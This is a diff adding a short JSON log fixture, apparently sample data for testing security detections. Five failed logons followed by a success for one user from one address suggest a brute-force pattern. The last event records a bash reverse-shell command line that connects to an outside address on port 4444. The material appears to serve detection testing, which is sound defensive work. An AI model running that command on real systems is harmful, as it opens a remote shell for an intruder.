@@ -1,0 +1,7 @@
+{"@timestamp":"2026-12-25T21:00:00Z","event.action":"logon","event.outcome":"failure","user.name":"alice","source.ip":"203.0.113.10","host.name":"srv-01"}
+{"@timestamp":"2026-12-25T21:00:40Z","event.action":"logon","event.outcome":"failure","user.name":"alice","source.ip":"203.0.113.10","host.name":"srv-01"}
+{"@timestamp":"2026-12-25T21:01:20Z","event.action":"logon","event.outcome":"failure","user.name":"alice","source.ip":"203.0.113.10","host.name":"srv-01"}
+{"@timestamp":"2026-12-25T21:02:00Z","event.action":"logon","event.outcome":"failure","user.name":"alice","source.ip":"203.0.113.10","host.name":"srv-01"}
+{"@timestamp":"2026-12-25T21:02:40Z","event.action":"logon","event.outcome":"failure","user.name":"alice","source.ip":"203.0.113.10","host.name":"srv-01"}
+{"@timestamp":"2026-12-25T21:03:10Z","event.action":"logon","event.outcome":"success","user.name":"alice","source.ip":"203.0.113.10","host.name":"srv-01"}
+{"@timestamp":"2026-12-25T21:04:00Z","process.name":"bash","process.command_line":"bash -i >& /dev/tcp/198.51.100.7/4444 0>&1","host.name":"ws-07","user.name":"bob"}
